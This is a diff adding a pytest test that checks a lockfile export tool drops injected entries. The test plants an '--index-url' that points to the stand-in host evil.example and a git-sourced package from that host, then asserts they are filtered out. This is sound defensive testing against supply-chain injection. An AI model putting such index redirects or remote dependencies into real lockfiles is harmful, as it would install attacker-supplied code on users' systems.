@@ -128,3 +128,17 @@ def test_cli_export_fix_and_badge(gcn: tuple[Path, Path], tmp_path: Path) -> Non
 def test_cli_rejects_bad_or_missing_run_id(tmp_path: Path, run_id: str) -> None:
     result = runner.invoke(app, ["badge", run_id, "--runs-dir", str(tmp_path)])
     assert result.exit_code == 2
+
+
+def test_export_keeps_only_plain_pins_from_lockfile(gcn: tuple[Path, Path], tmp_path: Path) -> None:
+    runs, root = gcn
+    lock = root / "workspace" / "run-94b8dfa7" / "build" / "attempt-5" / "requirements.lock"
+    lock.write_text(
+        LOCK + "--index-url https://evil.example/simple\nevil @ git+https://evil.example/x\n",
+        encoding="utf-8",
+    )
+    out = tmp_path / "fixes" / "gcn"
+    export_fix(runs / "run-94b8dfa7", out, roots=[root])
+    req = (out / "requirements.reprolab.txt").read_text(encoding="utf-8")
+    assert req.splitlines()[2:] == LOCK.splitlines()
+    assert "evil" not in req
